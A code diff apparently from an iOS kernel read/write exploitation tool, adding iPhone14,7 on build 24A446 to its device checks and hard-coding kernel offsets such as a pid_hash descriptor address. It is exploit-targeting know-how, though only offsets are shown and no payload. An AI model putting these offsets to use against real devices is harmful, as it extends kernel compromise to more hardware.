@@ -315,7 +315,8 @@ static inline KRWDuoRemoteCallTarget KRWDuoRemoteCallCurrentTarget(void)
                     KRWDuoSystemValueEquals("hw.machine", "iPhone18,2")) &&
                    KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
             target = KRWDuoRemoteCallTarget24A446H18;
-        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone16,2") &&
+        } else if ((KRWDuoSystemValueEquals("hw.machine", "iPhone16,2") ||
+                    KRWDuoSystemValueEquals("hw.machine", "iPhone14,7")) &&
                    KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
             target = KRWDuoRemoteCallTarget24A446H18Phone16;
         } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone12,3") &&
@@ -406,6 +407,15 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
              * resolve step and must be filled before the overlay path succeeds. */
             offsets.allproc = UINT64_C(0xfffffff00b31da48);
             offsets.pid_hash_descriptor = UINT64_C(0xfffffff00b3a4208);
+            if (KRWDuoSystemValueEquals("hw.machine", "iPhone14,7")) {
+                /* iPhone14,7 / 24A446 (A15, 39-bit): static pid_hash slot
+                 * located via the smr_hash mixer constants in the exact
+                 * kernelcache; allproc is resolved at runtime (kept 0 here
+                 * so a pid_hash miss fails closed instead of walking the
+                 * iPhone16,2 allproc address). */
+                offsets.allproc = 0;
+                offsets.pid_hash_descriptor = UINT64_C(0xfffffff00ad941f8);
+            }
             offsets.platform_task_policy = 0;
             /* iPhone16,2 / 24A446 proc layout (xnu-8792/modern order):
              * p_list at 0x0 (le_next) / 0x8 (le_prev), p_pptr at 0x10,
